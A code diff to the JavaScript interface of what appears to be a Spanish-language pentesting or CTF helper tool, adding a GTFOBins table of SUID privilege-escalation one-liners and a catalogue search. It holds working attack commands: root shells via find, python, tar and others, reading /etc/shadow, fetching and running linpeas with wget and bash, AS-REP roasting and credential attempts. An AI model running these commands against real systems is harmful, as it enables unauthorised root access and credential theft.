@@ -339,7 +339,7 @@ const ACTIONS={
   privesc:[
     ['sudo -l','sudo -l'],
     ['id / grupos','id'],
-    ['Buscar SUID','find / -perm -4000 -type f 2>/dev/null'],
+    ['Buscar SUID','find / -perm -4000 -type f 2>/dev/null || true'],
     ['Capabilities','getcap -r / 2>/dev/null'],
     ['Cron del sistema','cat /etc/crontab; ls -la /etc/cron.*'],
     ['¿/etc/passwd escribible?','ls -l /etc/passwd'],
@@ -468,8 +468,8 @@ function explainCmd(cmd){ for(const [re,d] of TOOL_DESC){ if(re.test(cmd)) retur
 const SEEN_REACT=new Set();
 const REACT_RULES=[
   {id:'root', re:/uid=0\(root\)|\broot@[\w.-]+:\~/, tip:'¡Acceso root! Captura la flag y documenta.', acts:[['Leer root.txt','cat /root/root.txt'],['id','id']]},
-  {id:'wwwdata', re:/uid=\d+\(www-data\)|www-data@/i, tip:'Shell como www-data → ahora escala privilegios.', acts:[['sudo -l','sudo -l'],['Buscar SUID','find / -perm -4000 -type f 2>/dev/null'],['linpeas','wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh -O /tmp/lp.sh && bash /tmp/lp.sh']]},
-  {id:'usershell', re:/\buid=\d+\((?!root\b|www-data\b)\w+\)/, tip:'Shell de usuario → enumera para escalar.', acts:[['sudo -l','sudo -l'],['Buscar SUID','find / -perm -4000 -type f 2>/dev/null'],['Grupos','id']]},
+  {id:'wwwdata', re:/uid=\d+\(www-data\)|www-data@/i, tip:'Shell como www-data → ahora escala privilegios.', acts:[['sudo -l','sudo -l'],['Buscar SUID','find / -perm -4000 -type f 2>/dev/null || true'],['linpeas','wget https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh -O /tmp/lp.sh && bash /tmp/lp.sh']]},
+  {id:'usershell', re:/\buid=\d+\((?!root\b|www-data\b)\w+\)/, tip:'Shell de usuario → enumera para escalar.', acts:[['sudo -l','sudo -l'],['Buscar SUID','find / -perm -4000 -type f 2>/dev/null || true'],['Grupos','id']]},
   {id:'ftpanon', re:/Anonymous login successful|230.*[Aa]nonymous/, tip:'FTP anónimo permitido → descarga el contenido.', acts:[['Entrar anónimo','ftp {IP}'],['Descargar todo','wget -r ftp://anonymous:anonymous@{IP}/']]},
   {id:'smbshare', re:/Sharename|Disk {2,}|IPC\$/, tip:'Shares SMB visibles → conéctate a los interesantes.', acts:[['Conectar a share','smbclient //{IP}/<share> -N'],['Permisos (smbmap)','smbmap -H {IP}']]},
   {id:'nfs', re:/Export list for|\/\w+ +\*|\(everyone\)/, tip:'Export NFS detectado → móntalo para leerlo.', acts:[['Ver exports','showmount -e {IP}'],['Montar','sudo mkdir -p /mnt/nfs && sudo mount -t nfs {IP}:<ruta> /mnt/nfs']]},
@@ -478,8 +478,42 @@ const REACT_RULES=[
   {id:'asrep', re:/\$krb5asrep\$|svc-admin|backup@/i, tip:'Rastro de Kerberos/AD → AS-REP roasting.', acts:[['AS-REP roast','impacket-GetNPUsers {DOM}/ -no-pass -usersfile users.txt -dc-ip {IP} -request -format hashcat'],['Crackear (hashcat)','hashcat -m 18200 hash.txt /usr/share/wordlists/rockyou.txt']]},
   {id:'creds', re:/'password'\s*=>|password\s*[:=]\s*\S{3,}/i, tip:'Posibles credenciales en la salida → pruébalas.', acts:[['Probar por SSH','ssh <user>@{IP}'],['Probar SMB','netexec smb {IP} -u <user> -p <pass>'],['Probar su','su root']]},
 ];
+// GTFOBins: binarios SUID explotables y cómo (el comando se ejecuta DENTRO del shell de la víctima)
+const GTFOBINS={
+  'nmap':"nmap --interactive  → luego escribe: !sh",
+  'find':"find . -exec /bin/sh -p \\; -quit",
+  'vim':"vim -c ':!/bin/sh -p'   (o :py3 import os;os.execl('/bin/sh','sh','-p'))",
+  'vi':"vi -c ':!/bin/sh -p'",
+  'bash':"bash -p",
+  'dash':"dash -p",
+  'less':"less /etc/profile  → luego: !/bin/sh -p",
+  'more':"more /etc/profile  → luego: !/bin/sh -p",
+  'nano':"nano  → ^R ^X  y ejecuta: reset; sh 1>&0 2>&0",
+  'awk':"awk 'BEGIN {system(\"/bin/sh\")}'",
+  'python':"python -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'",
+  'python3':"python3 -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'",
+  'perl':"perl -e 'use POSIX qw(setuid);setuid(0);exec \"/bin/sh\";'",
+  'ruby':"ruby -e 'Process::Sys.setuid(0);exec \"/bin/sh\"'",
+  'env':"env /bin/sh -p",
+  'man':"man man  → luego: !/bin/sh",
+  'tar':"tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+  'zip':"zip x.zip x -T -TT 'sh #'",
+  'gdb':"gdb -nx -ex 'python import os;os.setuid(0)' -ex '!sh' -ex quit",
+  'make':"make -s --eval=$'x:\\n\\t-/bin/sh -p'",
+  'cp':"cp: sobrescribe /etc/passwd con un root sin clave, o copia archivos de root",
+  'cat':"cat /etc/shadow   (leer archivos protegidos como root)",
+  'base64':"base64 /etc/shadow | base64 -d   (leer archivos protegidos)",
+  'php':"php -r \"pcntl_exec('/bin/sh',['-p']);\"",
+  'pppd':"pppd: CVE-2020-8597 (buffer overflow en EAP). Busca el exploit (searchsploit pppd)",
+  'openssl':"openssl: lee archivos de root  (openssl enc -in /etc/shadow)",
+};
+const SEEN_SUID=new Set();
 function reactToLine(s){ if(!s) return;
   REACT_RULES.forEach(r=>{ if(SEEN_REACT.has(r.id)) return; if(r.re.test(s)){ SEEN_REACT.add(r.id); UI.liveSugg.push([r.tip,r.acts]); termLine('m','💡 '+r.tip); if(UI.ip) renderNextStep(); } });
+  // SUID: si una línea es una ruta a un binario, y es explotable por GTFOBins, muéstralo
+  const mm=s.trim().match(/^(\/(?:usr\/|usr\/local\/)?s?bin\/[\w.\-]+)$/);
+  if(mm){ const bin=mm[1].split('/').pop(); const g=GTFOBINS[bin]||GTFOBINS[bin.split('.')[0]];
+    if(g && !SEEN_SUID.has(bin)){ SEEN_SUID.add(bin); termLine('ok','💡 SUID explotable → '+bin+':  '+g); } }
 }
 
 const subCmd=c=>String(c).replace(/\{IP\}/g,UI.ip||'<IP>').replace(/\{DOM\}/g,($('#in-dom').value.trim()||'<DOM>')).replace(/\{LHOST\}/g,UI.lhost||'<LHOST>');
@@ -491,7 +525,7 @@ function runAction(raw){
 }
 function mkBtn(label,color,border){ const b=el('<button class="btn"><i class="ti ti-player-play" style="font-size:12px;vertical-align:-1px"></i> '+esc(label)+'</button>'); b.style.color=color; b.style.borderColor=border; return b; }
 function actRow(list,opts){
-  opts=opts||{}; const learn = UI.level==='aprendizaje';
+  opts=opts||{}; const learn = opts.forceList || UI.level==='aprendizaje';
   const row=document.createElement('div'); row.className='act-row'+(learn?' learn':'');
   list.forEach(a=>{
     const cell=document.createElement('div'); cell.className='act-cell';
@@ -500,7 +534,7 @@ function actRow(list,opts){
     line.appendChild(b);
     if(opts.edit){ const e2=el('<button class="btn" title="editar antes de ejecutar"><i class="ti ti-pencil"></i></button>'); e2.style.color='var(--muted)'; e2.style.borderColor='var(--line)'; e2.style.padding='6px 8px'; e2.onclick=()=>{ cmdIn.value=subCmd(a[1]); cmdIn.focus(); }; line.appendChild(e2); }
     cell.appendChild(line);
-    if(learn){ const d=a[2]||explainCmd(a[1]); if(d){ const dd=el('<span class="act-desc"></span>'); dd.textContent=d; cell.appendChild(dd); } }
+    if(learn || opts.showDesc){ const d=a[2]||explainCmd(a[1]); if(d){ const dd=el('<span class="act-desc"></span>'); dd.textContent=d; cell.appendChild(dd); } }
     row.appendChild(cell);
   });
   return row;
@@ -518,10 +552,18 @@ function buildActions(v, box, opts){
     wrap.appendChild(actRow(ctx,{color:'var(--green)',border:'#1c5a3e',focusTerm:true}));
   }
   if(base.length){
-    if(ctx.length) wrap.appendChild(el('<div class="sugg-h" style="margin-top:14px"><i class="ti ti-list"></i> Catálogo</div>'));
-    wrap.appendChild(actRow(base,{color:'var(--cyan)',border:'var(--line)',edit:true}));
+    wrap.appendChild(el('<div class="sugg-h" style="margin-top:'+(ctx.length?'14px':'0')+'"><i class="ti ti-list"></i> Catálogo <span class="muted" style="font-weight:400;font-size:11px">· '+base.length+' acciones</span></div>'));
+    const sb=el('<input class="cat-search" placeholder="Buscar en el catálogo (herramienta o acción)…">');
+    const lb=document.createElement('div');
+    const draw=(q)=>{ lb.innerHTML=''; const ql=(q||'').trim().toLowerCase();
+      const fl=base.filter(a=>((a[0]+' '+a[1]+' '+(a[2]||explainCmd(a[1])||'')).toLowerCase().includes(ql)));
+      if(!fl.length){ lb.appendChild(el('<p class="muted" style="font-size:11px;margin-top:6px">Sin coincidencias para «'+esc(q)+'».</p>')); return; }
+      lb.appendChild(actRow(fl,{color:'var(--cyan)',border:'var(--line)',edit:true,forceList:true,showDesc:true}));
+    };
+    sb.addEventListener('input',()=>draw(sb.value));
+    wrap.appendChild(sb); wrap.appendChild(lb); draw('');
   }
-  wrap.appendChild(el('<p class="muted" style="margin-top:10px;font-size:11px">▶ ejecuta al instante · ✎ edítalo antes en la terminal.'+(UI.level==='aprendizaje'?' Modo aprendizaje: cada acción trae su explicación.':'')+'</p>'));
+  wrap.appendChild(el('<p class="muted" style="margin-top:10px;font-size:11px">▶ ejecuta al instante · ✎ edítalo antes en la terminal · cada acción trae su explicación.</p>'));
   box.appendChild(wrap);
 }
 function renderActions(v){ if(v==='doctor'){ renderDoctor(); return; } buildActions(v, $('#gv-desc')); }
